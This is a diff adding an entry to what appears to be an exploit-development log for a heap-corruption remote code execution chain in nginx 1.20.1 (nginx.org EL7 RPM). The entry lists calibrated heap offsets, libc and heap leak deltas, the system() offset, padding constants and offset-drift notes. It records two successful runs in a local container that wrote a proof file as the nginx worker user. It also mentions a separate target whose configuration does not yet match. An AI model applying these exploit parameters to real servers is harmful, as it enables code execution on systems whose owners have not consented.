@@ -1007,6 +1007,75 @@
       "scripts": [
         "phase10_tx/c7lab/scripts/stage2/stage2b_worker_audit.sh"
       ]
+    },
+    {
+      "id": "PH10-RIFT-RPM-01",
+      "title": "Stage I port to nginx.org EL7 RPM build (nginx-1.20.1-1.el7.ngx, centos:7 glibc 2.17-317): PoolSlip x Rift worker-level system() reproduced in c7rpm with calibrated H0_OFF=0xfc030/CMD_HOLDER_OFF=0x27680 (2/2 real runs + 1 earlier run = 3/3), proof /tmp/rce_proof uid=999(nginx); target config still does not match (zero target requests)",
+      "ts_utc": "2026-12-18T02:50Z/02:53Z",
+      "target_requests": 0,
+      "writes": "none on target; local container c7rpm on VPS 104.248.156.75 only",
+      "lab": {
+        "container": "c7rpm (centos:7 + nginx-1.20.1-1.el7.ngx.x86_64.rpm, gcc 4.8.5, glibc 2.17-317.el7, openssl-libs 1.0.2k, worker uid=999(nginx) gid=998(nginx))",
+        "config": "/lab/nginx_src.conf (same trigger shape as c7nginx source-build lab), listen 19323 --network host",
+        "scripts": [
+          "phase10_tx/c7lab/scripts/scenario_v5r.py",
+          "run_v5r.sh",
+          "c7rpm_setup.sh"
+        ]
+      },
+      "calibration": {
+        "S": "0xfc040",
+        "H0": "0xfc030",
+        "cmd_holder_off": "0x27680",
+        "T_field_minus_S": "0x2070",
+        "v_pool_chunk": "0xfe060",
+        "cleanup_field_off": "0xfe0b0",
+        "candidates_in_block": 52
+      },
+      "constants_vs_source_build": {
+        "N_PAD": 5088,
+        "K_ESC": 1072,
+        "TARGET_OFF": "0x2070",
+        "HOLE": "0x1820",
+        "V_OFF": "0x810",
+        "H0_OFF_rpm": "0xfc030",
+        "H0_OFF_src": "0xfc0e0",
+        "CMD_HOLDER_OFF_rpm": "0x27680",
+        "CMD_HOLDER_OFF_src": "0x27730",
+        "libc_leak_delta_rpm": "-0x17492e0",
+        "libc_leak_delta_src": "-0x17482e0",
+        "heap_leak_delta_rpm": "0x27618",
+        "heap_leak_delta_src": "0x276c8",
+        "system_off": "0x432c0"
+      },
+      "offset_drift_note": "H0_OFF/CMD_HOLDER_OFF/hr-heap_lo shift by 0x10 between start environments (manual start from / -> 0xfc020/0x27670/0x27608; run_v5r.sh with cd /lab -> 0xfc030/0x27680/0x27618, stable over 5 calibrations); recalibrate per start environment",
+      "real_runs": [
+        {
+          "run": 1,
+          "heap": "0x56d3cca77000-0x56d3ccb08000",
+          "libc": "0x759420f31000",
+          "yyyy": "0x7128",
+          "target": "2871",
+          "proof": "/tmp/rce_proof uid=999(nginx) gid=998(nginx) groups=998(nginx)"
+        },
+        {
+          "run": 2,
+          "heap": "0x5605c1a3f000-0x5605c1ad0000",
+          "libc": "0x7a750dfd9000",
+          "yyyy": "0x6078",
+          "target": "7860",
+          "proof": "/tmp/rce_proof uid=999(nginx) gid=998(nginx) groups=998(nginx)"
+        }
+      ],
+      "conclusion": "stage I works on both source-built and nginx.org EL7 RPM builds of nginx 1.20.1; target config lacks trigger shape (REPORT 3.13) so not directly applicable; local proof only",
+      "evidence": [
+        "phase10_tx/c7lab/evidence/v5r_calib.log",
+        "phase10_tx/c7lab/evidence/v5r_run1.log",
+        "phase10_tx/c7lab/evidence/v5r_run2.log",
+        "phase10_tx/c7lab/evidence/v5r_rce_proof.txt",
+        "phase10_tx/c7lab/evidence/heapdump_v5r.bin.runs.json",
+        "phase10_tx/c7lab/evidence/heapdump_v5r.bin.json"
+      ]
     }
   ]
 }
